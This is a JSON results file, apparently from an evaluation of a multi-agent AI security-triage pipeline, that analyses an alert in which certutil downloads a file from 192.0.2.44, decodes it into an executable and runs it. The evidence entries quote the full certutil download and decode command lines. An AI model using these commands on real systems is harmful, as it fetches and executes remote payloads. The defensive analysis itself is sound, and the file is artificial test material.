@@ -1,0 +1,450 @@
+{
+ "alert_id": "EVAL-06",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v2",
+ "severity_ceiling": {
+  "level": "high",
+  "reason": "strongest behavior: payload_download; no impact or hands-on activity shown"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "EVAL-06",
+  "severity": "high",
+  "summary": "Alert EVAL-06 on host WS-MKT-09 indicates that certutil.exe was used via command-line execution to download a file from an external IP address (192.0.2.44) into a user-writable directory (C:\\Users\\Public\\a.txt). Subsequently, certutil.exe decoded this downloaded file into an executable payload (C:\\Users\\Public\\a.exe), which was then executed.",
+  "claims": [
+   {
+    "text": "The alerting tool reported that certutil was used with network and decode arguments on host WS-MKT-09.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "Certutil.exe downloaded an external file from 192.0.2.44 into C:\\Users\\Public\\a.txt.",
+    "evidence_ids": [
+     "LN-2"
+    ]
+   },
+   {
+    "text": "Cmd.exe (pid 8100) spawned certutil.exe to download the external file.",
+    "evidence_ids": [
+     "LN-6"
+    ]
+   },
+   {
+    "text": "Certutil.exe decoded C:\\Users\\Public\\a.txt into C:\\Users\\Public\\a.exe.",
+    "evidence_ids": [
+     "LN-3"
+    ]
+   },
+   {
+    "text": "Cmd.exe (pid 8100) spawned certutil.exe to decode the file.",
+    "evidence_ids": [
+     "LN-7"
+    ]
+   },
+   {
+    "text": "Cmd.exe executed the decoded binary C:\\Users\\Public\\a.exe on host WS-MKT-09.",
+    "evidence_ids": [
+     "LN-8"
+    ]
+   },
+   {
+    "text": "The indicator IP 192.0.2.44 was previously observed in past alert PA-2026-1108 involving certutil downloading a file.",
+    "evidence_ids": [
+     "TI-4"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-2",
+     "LN-4",
+     "LN-6",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1140",
+    "name": "Deobfuscate/Decode Files or Information",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-3",
+     "LN-7",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1204",
+    "name": "User Execution",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-8",
+     "TI-3"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-MKT-09 from the network to prevent further download or lateral movement.",
+   "Collect and quarantine the downloaded payload and decoded executable from C:\\Users\\Public\\ for forensic analysis.",
+   "Check for persistence mechanisms created by user CORP\\pbrown or processes spawned from C:\\Users\\Public\\a.exe.",
+   "Perform network threat hunting for connections to external IP 192.0.2.44 across other endpoints.",
+   "Tune EDR detection rules for suspicious certutil.exe invocations using -urlcache and -decode arguments."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-MKT-09: 'certutil used with network and decode arguments'. Description: 'certutil.exe ran with -urlcache and -decode.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 8110 certutil.exe: certutil used to download a file; command line 'certutil.exe -urlcache -split -f http://192.0.2.44/a.txt C:\\\\Users\\\\Public\\\\a.txt'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8110 C:\\Windows\\System32\\certutil.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\pbrown; command line 'certutil.exe -urlcache -split -f http://192.0.2.44/a.txt C:\\\\Users\\\\Public\\\\a.txt'; 1 connections to 192.0.2.44:80",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 8120 certutil.exe: certutil used to decode a file; command line 'certutil.exe -decode C:\\\\Users\\\\Public\\\\a.txt C:\\\\Users\\\\Public\\\\a.exe'",
+    "tags": [
+     "obfuscation"
+    ]
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8120 C:\\Windows\\System32\\certutil.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\pbrown; command line 'certutil.exe -decode C:\\\\Users\\\\Public\\\\a.txt C:\\\\Users\\\\Public\\\\a.exe'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "LN-8",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8130 C:\\Users\\Public\\a.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\pbrown; command line 'C:\\\\Users\\\\Public\\\\a.exe'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "TI-4",
+    "source_agent": "threat_intel_analyst",
+    "tool": "check_indicator_history",
+    "summary": "ip '192.0.2.44' seen in 1 past alert(s): PA-2026-1108 (true_positive, medium): certutil downloaded a file from the internet",
+    "tags": [
+     "past_true_positive"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 192.0.2.44:80 (no domain) x1 from pid [8110]",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1140 'Deobfuscate/Decode Files or Information' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204 'User Execution' (tactics: execution)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 2,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "EVAL-06",
+  "severity": "high",
+  "summary": "Alert EVAL-06 on host WS-MKT-09 indicates that certutil.exe was used via command-line execution to download a file from an external IP address (192.0.2.44) into a user-writable directory (C:\\Users\\Public\\a.txt). Subsequently, certutil.exe decoded this downloaded file into an executable payload (C:\\Users\\Public\\a.exe), which was then executed.",
+  "claims": [
+   {
+    "text": "The alerting tool reported that certutil was used with network and decode arguments on host WS-MKT-09.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "Cmd.exe spawned certutil.exe to download an external file from 192.0.2.44 into C:\\Users\\Public\\a.txt.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-6"
+    ]
+   },
+   {
+    "text": "Cmd.exe spawned certutil.exe to decode C:\\Users\\Public\\a.txt into C:\\Users\\Public\\a.exe.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-7"
+    ]
+   },
+   {
+    "text": "Cmd.exe executed the decoded binary C:\\Users\\Public\\a.exe on host WS-MKT-09.",
+    "evidence_ids": [
+     "LN-8"
+    ]
+   },
+   {
+    "text": "The indicator IP 192.0.2.44 was previously observed in past alert PA-2026-1108 involving certutil downloading a file.",
+    "evidence_ids": [
+     "TI-4"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-2",
+     "LN-4",
+     "LN-6",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1140",
+    "name": "Deobfuscate/Decode Files or Information",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-3",
+     "LN-7",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1204",
+    "name": "User Execution",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-8",
+     "TI-3"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-MKT-09 from the network to prevent further download or lateral movement.",
+   "Collect and quarantine the downloaded payload and decoded executable from C:\\Users\\Public\\ for forensic analysis.",
+   "Check for persistence mechanisms created by user CORP\\pbrown or processes spawned from C:\\Users\\Public\\a.exe.",
+   "Perform network threat hunting for connections to external IP 192.0.2.44 across other endpoints.",
+   "Tune EDR detection rules for suspicious certutil.exe invocations using -urlcache and -decode arguments."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-MKT-09: 'certutil used with network and decode arguments'. Description: 'certutil.exe ran with -urlcache and -decode.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 8110 certutil.exe: certutil used to download a file; command line 'certutil.exe -urlcache -split -f http://192.0.2.44/a.txt C:\\\\Users\\\\Public\\\\a.txt'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8110 C:\\Windows\\System32\\certutil.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\pbrown; command line 'certutil.exe -urlcache -split -f http://192.0.2.44/a.txt C:\\\\Users\\\\Public\\\\a.txt'; 1 connections to 192.0.2.44:80",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 8120 certutil.exe: certutil used to decode a file; command line 'certutil.exe -decode C:\\\\Users\\\\Public\\\\a.txt C:\\\\Users\\\\Public\\\\a.exe'",
+    "tags": [
+     "obfuscation"
+    ]
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8120 C:\\Windows\\System32\\certutil.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\pbrown; command line 'certutil.exe -decode C:\\\\Users\\\\Public\\\\a.txt C:\\\\Users\\\\Public\\\\a.exe'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "LN-8",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8130 C:\\Users\\Public\\a.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\pbrown; command line 'C:\\\\Users\\\\Public\\\\a.exe'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "TI-4",
+    "source_agent": "threat_intel_analyst",
+    "tool": "check_indicator_history",
+    "summary": "ip '192.0.2.44' seen in 1 past alert(s): PA-2026-1108 (true_positive, medium): certutil downloaded a file from the internet",
+    "tags": [
+     "past_true_positive"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 192.0.2.44:80 (no domain) x1 from pid [8110]",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1140 'Deobfuscate/Decode Files or Information' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204 'User Execution' (tactics: execution)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "revise",
+   "critic_issues": 3,
+   "check_issues": 0
+  },
+  {
+   "round": 1,
+   "critic_verdict": "revise",
+   "critic_issues": 2,
+   "check_issues": 0
+  },
+  {
+   "round": 2,
+   "critic_verdict": "approve",
+   "critic_issues": 0,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Investigate process events and network connections for certutil.exe on host WS-MKT-09, focusing on command lines, parent-child process relationships, and any outbound network activity or downloaded files."
+  },
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Static analysis of file (skipped because no file was provided in the alert)."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map the findings from log_network_analyst to MITRE ATT&CK techniques, and check past-alert history."
+  }
+ ],
+ "ledger_ids": [
+  "AL-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "LN-6",
+  "LN-7",
+  "LN-8",
+  "TI-1",
+  "TI-2",
+  "TI-3",
+  "TI-4"
+ ],
+ "totals": {
+  "model_calls": 15,
+  "api_calls": 6,
+  "cached_calls": 9,
+  "tool_calls": 24,
+  "input_tokens": 44422,
+  "output_tokens": 5653,
+  "thinking_tokens": 0,
+  "total_tokens": 50075,
+  "estimated_cost_usd": 0.0274591,
+  "wall_time_s": 23.027,
+  "rate_limit_wait_s": 0,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 5,
+  "reflection_tokens": 16594,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 3,
+   "report_writer": 3,
+   "critic": 3
+  }
+ }
+}
